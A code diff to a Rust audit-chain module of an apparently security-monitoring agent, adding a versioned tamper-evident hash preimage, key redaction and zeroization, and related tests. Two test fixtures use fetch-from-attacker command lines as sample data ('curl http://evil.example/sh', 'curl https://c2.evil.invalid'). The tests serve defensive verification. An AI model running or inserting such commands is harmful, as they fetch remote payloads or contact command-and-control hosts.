@@ -19,12 +19,37 @@ use crate::hmac::{ct_eq, hex, hmac_sha256, sha256};
 /// Genesis hash anchor for sequence 1 (`32` zero bytes in lowercase hex).
 pub const GENESIS_HASH: &str = "0000000000000000000000000000000000000000000000000000000000000000";
 
+/// Preimage schema version for seals emitted before the length-prefixed
+/// process-identity preimage existed. Verification must keep accepting these.
+pub const PREIMAGE_VERSION_V1: u32 = 1;
+/// Current preimage schema: `v2|`-tagged, length-prefixed process identity and
+/// a committed `detail_hash`. Matched byte-for-byte by WardenCloud.
+pub const PREIMAGE_VERSION_V2: u32 = 2;
+
+fn default_preimage_version() -> u32 {
+    PREIMAGE_VERSION_V1
+}
+
+fn is_legacy_preimage_version(v: &u32) -> bool {
+    *v <= PREIMAGE_VERSION_V1
+}
+
 /// Cryptographic seal embedded in `Finding.detail["audit_chain"]`.
-#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub struct AuditSeal {
     pub seq: u64,
     pub prev_hash: String,
     pub record_hash: String,
+    /// Which `canonical_preimage` variant produced `record_hash`. Absent on the
+    /// wire means legacy (`1`); the current agent emits `2`.
+    #[serde(default = "default_preimage_version")]
+    #[serde(skip_serializing_if = "is_legacy_preimage_version")]
+    pub preimage_version: u32,
+    /// SHA-256 commitment over the finding `detail` (without the audit fields),
+    /// carried so a remote verifier can reconstruct the v2 preimage without
+    /// re-implementing canonical JSON.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    pub detail_hash: String,
     #[serde(skip_serializing_if = "Option::is_none")]
     pub hmac_tag: Option<String>,
 }
@@ -38,7 +63,52 @@ pub struct VerifiableRecord {
     pub event_type: String,
     pub severity: String,
     pub pid: u32,
+    pub ppid: u32,
+    pub uid: u32,
+    pub comm: String,
+    pub exe: Option<String>,
+    pub cmdline: Option<String>,
+    pub cgroup: Option<String>,
+    pub starttime: Option<u64>,
+    pub wants_kill: bool,
+    pub target_pid: Option<u32>,
     pub summary: String,
+    pub detail_hash: String,
+}
+
+/// Deterministic SHA-256 commitment over `finding.detail`, excluding `"audit_chain"`
+/// itself so sealing and offline verification produce identical digests regardless
+/// of JSON object key ordering.
+pub fn canonical_detail_hash(detail: &serde_json::Value) -> String {
+    fn canonicalize(v: &serde_json::Value, drop_audit_chain: bool) -> serde_json::Value {
+        match v {
+            serde_json::Value::Object(map) => {
+                let mut entries: Vec<(&String, &serde_json::Value)> = map.iter().collect();
+                entries.sort_by(|a, b| a.0.cmp(b.0));
+                let mut out = serde_json::Map::new();
+                for (k, val) in entries {
+                    // DEFECT-03: Strip both the nested `audit_chain` object and every
+                    // flat `audit_*` seal field inserted by `seal_and_attach_audit()`
+                    // so offline verification matches the pre-seal digest. Matching
+                    // the whole `audit_` prefix keeps future seal fields (e.g.
+                    // `audit_preimage_version`, `audit_detail_hash`) from silently
+                    // changing historical digests.
+                    if drop_audit_chain && (k == "audit_chain" || k.starts_with("audit_")) {
+                        continue;
+                    }
+                    out.insert(k.clone(), canonicalize(val, false));
+                }
+                serde_json::Value::Object(out)
+            }
+            serde_json::Value::Array(arr) => {
+                serde_json::Value::Array(arr.iter().map(|x| canonicalize(x, false)).collect())
+            }
+            other => other.clone(),
+        }
+    }
+    let canon = canonicalize(detail, true);
+    let serialized = serde_json::to_string(&canon).unwrap_or_else(|_| "{}".to_string());
+    hex(&sha256(serialized.as_bytes()))
 }
 
 /// On-disk chain head: enough to resume the ledger after a restart without
@@ -57,7 +127,6 @@ const CHAIN_HEAD_VERSION: u32 = 1;
 const MAX_CHAIN_HEAD_BYTES: usize = 4096;
 
 /// Stateful, tamper-evident hash chain maintained inside `Detector`.
-#[derive(Debug)]
 pub struct AuditChain {
     next_seq: u64,
     last_hash: String,
@@ -65,6 +134,28 @@ pub struct AuditChain {
     /// Optional durable chain head. `None` (the default, and always the case
     /// for a `Detector` built in a test) keeps the chain purely in memory.
     state_path: Option<PathBuf>,
+}
+
+impl std::fmt::Debug for AuditChain {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("AuditChain")
+            .field("next_seq", &self.next_seq)
+            .field("last_hash", &self.last_hash)
+            .field(
+                "signing_key",
+                &self.signing_key.as_ref().map(|_| "<redacted>"),
+            )
+            .field("state_path", &self.state_path)
+            .finish()
+    }
+}
+
+impl Drop for AuditChain {
+    fn drop(&mut self) {
+        if let Some(ref mut key) = self.signing_key {
+            crate::hmac::zeroize_bytes(key);
+        }
+    }
 }
 
 impl Default for AuditChain {
@@ -110,10 +201,37 @@ impl AuditChain {
         };
         let mut chain = Self::new();
         chain.state_path = Some(path.clone());
-        let Some(bytes) =
-            crate::blind_spots::read_bounded_regular_nofollow_path(path, MAX_CHAIN_HEAD_BYTES)
-        else {
-            return chain;
+        // W8-L27: Distinguish genuine absence (ENOENT) from symlink/permission/I/O
+        // errors so silent chain resets never go unlogged.
+        let bytes = match std::fs::symlink_metadata(path) {
+            Err(e) if e.kind() == io::ErrorKind::NotFound => return chain,
+            Err(e) => {
+                log::error!(
+                    "audit_chain: failed to stat state file {} ({e}); starting a NEW chain at seq 1",
+                    path.display()
+                );
+                return chain;
+            }
+            Ok(meta) if !meta.file_type().is_file() => {
+                log::error!(
+                    "audit_chain: state file {} is not a regular file (possible symlink/FIFO); starting a NEW chain at seq 1",
+                    path.display()
+                );
+                return chain;
+            }
+            Ok(_) => match crate::blind_spots::read_bounded_regular_nofollow_path(
+                path,
+                MAX_CHAIN_HEAD_BYTES,
+            ) {
+                Some(b) => b,
+                None => {
+                    log::error!(
+                        "audit_chain: failed to read state file {}; starting a NEW chain at seq 1",
+                        path.display()
+                    );
+                    return chain;
+                }
+            },
         };
         match serde_json::from_slice::<ChainHead>(&bytes) {
             Ok(head)
@@ -143,7 +261,10 @@ impl AuditChain {
         if self.next_seq != 1 || self.last_hash != GENESIS_HASH {
             return;
         }
-        *self = Self::load_or_new(path);
+        let preserved_key = self.signing_key.take();
+        let mut loaded = Self::load_or_new(path);
+        loaded.signing_key = preserved_key;
+        *self = loaded;
     }
 
     /// Persist the current head atomically (`0600`, `O_NOFOLLOW`, no fsync).
@@ -174,13 +295,24 @@ impl AuditChain {
         self.next_seq = self.next_seq.saturating_add(1);
         let prev_hash = self.last_hash.clone();
 
-        let canonical = canonical_preimage(
+        let detail_hash = canonical_detail_hash(&finding.detail);
+        let canonical = canonical_preimage_v2(
             seq,
             finding.source_ts_ns,
             finding.event_type.as_str(),
             finding.severity.as_str(),
             finding.process.pid,
+            finding.process.ppid,
+            finding.process.uid,
+            &finding.process.comm,
+            finding.process.exe.as_deref(),
+            finding.process.cmdline.as_deref(),
+            finding.process.cgroup.as_deref(),
+            finding.process.starttime,
+            finding.wants_kill,
+            finding.target_pid,
             &finding.summary,
+            &detail_hash,
             &prev_hash,
         );
         let record_hash = hex(&sha256(canonical.as_bytes()));
@@ -194,6 +326,8 @@ impl AuditChain {
             seq,
             prev_hash,
             record_hash,
+            preimage_version: PREIMAGE_VERSION_V2,
+            detail_hash,
             hmac_tag,
         }
     }
@@ -207,30 +341,18 @@ fn is_sha256_hex(s: &str) -> bool {
 /// without any `fsync`. Atomic against process crashes; not against power loss
 /// (see [`AuditChain::persist`] for why that trade is deliberate).
 fn write_head_atomic_fast(path: &Path, data: &[u8]) -> io::Result<()> {
-    use std::io::Write as _;
-    use std::os::unix::fs::OpenOptionsExt;
-
-    let tmp = path.with_extension("json.tmp");
-    let result = (|| {
-        let mut f = std::fs::OpenOptions::new()
-            .write(true)
-            .create(true)
-            .truncate(true)
-            .mode(0o600)
-            .custom_flags(libc::O_NOFOLLOW | libc::O_CLOEXEC)
-            .open(&tmp)?;
-        f.write_all(data)?;
-        f.flush()?;
-        drop(f);
-        std::fs::rename(&tmp, path)
-    })();
-    if result.is_err() {
-        let _ = std::fs::remove_file(&tmp);
-    }
-    result
+    // W8-L27: Route audit-chain head persistence through `secure_fs::atomic_write`
+    // so parent directory verification, O_NOFOLLOW, 0600 mode, and atomic renameat
+    // are enforced consistently across all Warden state files.
+    crate::secure_fs::atomic_write(path, data, 0o600, crate::secure_fs::TrustPolicy::audit())
+        .map(|_| ())
+        .map_err(|e| io::Error::other(format!("{e:#}")))
 }
 
-fn canonical_preimage(
+/// Legacy (pre-`v2`) preimage retained so historical ledgers and Cloud records
+/// emitted by earlier candidates still verify. Do not change: it is a wire
+/// contract with existing Cloud data.
+fn canonical_preimage_v1(
     seq: u64,
     ts_ns: u64,
     event_type: &str,
@@ -240,6 +362,64 @@ fn canonical_preimage(
     prev_hash: &str,
 ) -> String {
     format!("{seq}|{ts_ns}|{event_type}|{severity}|{pid}|{summary}|{prev_hash}")
+}
+
+/// Current preimage. The `v2|` tag makes the schema explicit; every variable
+/// string is length-prefixed so no combination of separators inside `comm`,
+/// `exe`, `cmdline`, `cgroup`, `summary` or `detail_hash` can be shifted without
+/// changing the hash. WardenCloud mirrors this byte-for-byte in
+/// `internal/proto/proto.go::verifyAuditSealPreimageV2`.
+#[allow(clippy::too_many_arguments)]
+fn canonical_preimage_v2(
+    seq: u64,
+    ts_ns: u64,
+    event_type: &str,
+    severity: &str,
+    pid: u32,
+    ppid: u32,
+    uid: u32,
+    comm: &str,
+    exe: Option<&str>,
+    cmdline: Option<&str>,
+    cgroup: Option<&str>,
+    starttime: Option<u64>,
+    wants_kill: bool,
+    target_pid: Option<u32>,
+    summary: &str,
+    detail_hash: &str,
+    prev_hash: &str,
+) -> String {
+    // WRD-25: Bind ppid, cgroup, starttime, and wants_kill into the canonical
+    // preimage so forensic process-identity and response intent are tamper-evident.
+    let exe_s = exe.unwrap_or("");
+    let cmd_s = cmdline.unwrap_or("");
+    let cg_s = cgroup.unwrap_or("");
+    let st_s = starttime.map(|s| s.to_string()).unwrap_or_default();
+    let kill_s = if wants_kill { "1" } else { "0" };
+    let tpid_s = target_pid.map(|p| p.to_string()).unwrap_or_default();
+    format!(
+        "v2|{seq}|{ts_ns}|{}:{}|{}:{}|{pid}|{ppid}|{uid}|{}:{}|{}:{}|{}:{}|{}:{}|{}:{}|{kill_s}|{}:{}|{}:{}|{}:{}|{prev_hash}",
+        event_type.len(),
+        event_type,
+        severity.len(),
+        severity,
+        comm.len(),
+        comm,
+        exe_s.len(),
+        exe_s,
+        cmd_s.len(),
+        cmd_s,
+        cg_s.len(),
+        cg_s,
+        st_s.len(),
+        st_s,
+        tpid_s.len(),
+        tpid_s,
+        summary.len(),
+        summary,
+        detail_hash.len(),
+        detail_hash,
+    )
 }
 
 /// Independently verify a sequence of persisted findings for deletion,
@@ -265,15 +445,37 @@ pub fn verify_chain(
                 rec.seal.seq
             ));
         }
-        let canonical = canonical_preimage(
-            rec.seal.seq,
-            rec.ts_ns,
-            &rec.event_type,
-            &rec.severity,
-            rec.pid,
-            &rec.summary,
-            &rec.seal.prev_hash,
-        );
+        let canonical = if rec.seal.preimage_version >= PREIMAGE_VERSION_V2 {
+            canonical_preimage_v2(
+                rec.seal.seq,
+                rec.ts_ns,
+                &rec.event_type,
+                &rec.severity,
+                rec.pid,
+                rec.ppid,
+                rec.uid,
+                &rec.comm,
+                rec.exe.as_deref(),
+                rec.cmdline.as_deref(),
+                rec.cgroup.as_deref(),
+                rec.starttime,
+                rec.wants_kill,
+                rec.target_pid,
+                &rec.summary,
+                &rec.detail_hash,
+                &rec.seal.prev_hash,
+            )
+        } else {
+            canonical_preimage_v1(
+                rec.seal.seq,
+                rec.ts_ns,
+                &rec.event_type,
+                &rec.severity,
+                rec.pid,
+                &rec.summary,
+                &rec.seal.prev_hash,
+            )
+        };
         let recomputed = hex(&sha256(canonical.as_bytes()));
         if rec.seal.record_hash != recomputed {
             return Err(format!(
@@ -343,7 +545,17 @@ mod tests {
                 event_type: f.event_type.as_str().to_string(),
                 severity: f.severity.as_str().to_string(),
                 pid: f.process.pid,
+                ppid: f.process.ppid,
+                uid: f.process.uid,
+                comm: f.process.comm.clone(),
+                exe: f.process.exe.clone(),
+                cmdline: f.process.cmdline.clone(),
+                cgroup: f.process.cgroup.clone(),
+                starttime: f.process.starttime,
+                target_pid: f.target_pid,
+                wants_kill: f.wants_kill,
                 summary: f.summary.clone(),
+                detail_hash: canonical_detail_hash(&f.detail),
             });
         }
         assert!(verify_chain(&recs, Some(key)).is_ok());
@@ -393,5 +605,147 @@ mod tests {
         assert_eq!(reset.seq(), 0);
 
         let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn sec_h03_audit_chain_binds_exe_cmdline_detail_and_preserves_key_on_set_state_path() {
+        let key = b"super-secret-hmac-key-32bytes!!!";
+        let mut chain = AuditChain::with_hmac_key(key.to_vec());
+        // Debug output must never leak signing_key bytes
+        let dbg = format!("{chain:?}");
+        assert!(dbg.contains("<redacted>"));
+        assert!(!dbg.contains("super-secret"));
+
+        // set_state_path must preserve signing_key
+        let tmp = std::env::temp_dir().join(format!("warden-h03-{}.json", std::process::id()));
+        chain.set_state_path(Some(tmp.clone()));
+        let mut f = mk_finding(500, "exec event");
+        f.process.cmdline = Some("curl http://evil.example/sh".to_string());
+        f.detail = serde_json::json!({"reason": "suspicious_exec", "score": 95});
+        let seal = chain.seal_finding(&f);
+        assert!(
+            seal.hmac_tag.is_some(),
+            "signing_key must survive set_state_path"
+        );
+
+        let rec = VerifiableRecord {
+            seal,
+            ts_ns: f.source_ts_ns,
+            event_type: f.event_type.as_str().to_string(),
+            severity: f.severity.as_str().to_string(),
+            pid: f.process.pid,
+            ppid: f.process.ppid,
+            uid: f.process.uid,
+            comm: f.process.comm.clone(),
+            exe: f.process.exe.clone(),
+            cmdline: f.process.cmdline.clone(),
+            cgroup: f.process.cgroup.clone(),
+            starttime: f.process.starttime,
+            target_pid: f.target_pid,
+            wants_kill: f.wants_kill,
+            summary: f.summary.clone(),
+            detail_hash: canonical_detail_hash(&f.detail),
+        };
+        assert!(verify_chain(std::slice::from_ref(&rec), Some(key)).is_ok());
+
+        // Tampering with exe, cmdline, or detail_hash must break verification!
+        let mut bad_exe = rec.clone();
+        bad_exe.exe = Some("/usr/bin/true".to_string());
+        assert!(verify_chain(&[bad_exe], Some(key)).is_err());
+
+        let mut bad_cmd = rec.clone();
+        bad_cmd.cmdline = Some("ls".to_string());
+        assert!(verify_chain(&[bad_cmd], Some(key)).is_err());
+
+        let mut bad_detail = rec.clone();
+        bad_detail.detail_hash = canonical_detail_hash(&serde_json::json!({"reason": "benign"}));
+        assert!(verify_chain(&[bad_detail], Some(key)).is_err());
+
+        let _ = std::fs::remove_file(&tmp);
+    }
+
+    /// Cross-repo golden vector. The same inputs and expected hash are asserted
+    /// by `WardenCloud/internal/proto/proto_test.go`. If either canonicalizer
+    /// drifts, exactly one side of this vector changes and the mismatch is
+    /// caught before an agent/Cloud version skew can masquerade as tampering.
+    #[test]
+    fn v2_preimage_golden_vector_is_stable_across_rust_and_go() {
+        let preimage = canonical_preimage_v2(
+            7,
+            1_700_000_000_000,
+            "endpoint:network_connect",
+            "high",
+            4242,
+            1,
+            0,
+            "curl",
+            Some("/usr/bin/curl"),
+            Some("curl https://c2.evil.invalid"),
+            Some("/system.slice/warden.service"),
+            Some(12_345),
+            true,
+            Some(999),
+            "wire tap test",
+            &"aa".repeat(32),
+            GENESIS_HASH,
+        );
+        assert_eq!(
+            preimage,
+            "v2|7|1700000000000|24:endpoint:network_connect|4:high|4242|1|0|4:curl|13:/usr/bin/curl|28:curl https://c2.evil.invalid|28:/system.slice/warden.service|5:12345|1|3:999|13:wire tap test|64:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa|0000000000000000000000000000000000000000000000000000000000000000"
+        );
+        assert_eq!(
+            hex(&sha256(preimage.as_bytes())),
+            "de887ef9100270e4ec6e82c77f9737b7e55cf35265737fd1ced998d6536a0537"
+        );
+    }
+
+    /// Historical `v1` seals (7-field preimage) must keep verifying instead of
+    /// being reported as tampered after the `v2` rollout.
+    #[test]
+    fn legacy_v1_preimage_golden_vector_verifies() {
+        let preimage = canonical_preimage_v1(
+            1,
+            1_700_000_000_000,
+            "endpoint:network_connect",
+            "high",
+            4242,
+            "wire tap test",
+            GENESIS_HASH,
+        );
+        assert_eq!(
+            preimage,
+            "1|1700000000000|endpoint:network_connect|high|4242|wire tap test|0000000000000000000000000000000000000000000000000000000000000000"
+        );
+        let record_hash = hex(&sha256(preimage.as_bytes()));
+        assert_eq!(
+            record_hash,
+            "cc162ff7ca4532c5c9ff3d3ec76262c21baef46dc5f43e1fe8c4f82e98870171"
+        );
+        let rec = VerifiableRecord {
+            seal: AuditSeal {
+                seq: 1,
+                prev_hash: GENESIS_HASH.to_string(),
+                record_hash,
+                preimage_version: PREIMAGE_VERSION_V1,
+                detail_hash: String::new(),
+                hmac_tag: None,
+            },
+            ts_ns: 1_700_000_000_000,
+            event_type: "endpoint:network_connect".to_string(),
+            severity: "high".to_string(),
+            pid: 4242,
+            ppid: 1,
+            uid: 0,
+            comm: "curl".to_string(),
+            exe: Some("/usr/bin/curl".to_string()),
+            cmdline: None,
+            cgroup: None,
+            starttime: None,
+            wants_kill: false,
+            target_pid: None,
+            summary: "wire tap test".to_string(),
+            detail_hash: String::new(),
+        };
+        assert!(verify_chain(std::slice::from_ref(&rec), None).is_ok());
     }
 }
